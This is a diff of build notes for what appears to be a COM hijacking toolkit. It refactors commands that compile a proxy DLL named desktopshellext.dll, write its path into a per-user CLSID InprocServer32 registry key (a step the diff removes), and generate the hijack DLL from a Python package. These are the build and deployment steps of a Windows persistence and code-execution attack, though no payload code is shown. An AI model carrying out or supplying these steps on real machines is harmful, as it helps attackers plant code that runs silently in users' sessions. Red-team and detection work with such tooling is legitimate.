@@ -5,14 +5,9 @@ Run this in x64 Native Tools for Visual Studio Command Prompt
 ml64.exe /c stubs.asm /Fo stubs.obj
 cl.exe /LD /nologo proxy.cpp stubs.obj /Fe:desktopshellext.dll /link /DEF:desktopshellext.def /SUBSYSTEM:WINDOWS user32.lib
 
-Running generate_registry.exe:-
-
-g++ -std=c++17 -O2 -Wall -Wextra -I. -Ipipeline generate_registry.cpp pipeline/candidate.cpp pipeline/registry.cpp -o generate_registry.exe -static -mconsole -municode -ladvapi32
-.\generate_registry.exe "HKCU\Software\Classes\CLSID\{0968e258-16c7-4dba-aa86-462dd61e31a3}\InprocServer32" "C:\Windows\system32\desktopshellext.dll"
-
 
 Building COM Hijack DLL:
-python generate_proxy.py C:\Windows\system32\desktopshellext.dll desktopshellext
+py -m proxy.cli C:\Windows\system32\desktopshellext.dll desktopshellext
 
 compiling the com_hijack_candidates.cpp
 
@@ -38,8 +33,6 @@ Notes:
 
 Project layout:
   com_hijack_pipeline.cpp     thin entry point
-  generate_registry.cpp       thin entry point (shares pipeline/registry.cpp)
-  generate_proxy.py           thin entry point (calls proxy/ package)
   pipeline/                   C++ modules (candidate, command_runner, registry, ...)
-  proxy/                      Python modules (exports, writer, cli)
+  proxy/                      Python package (exports, writer, cli)
 
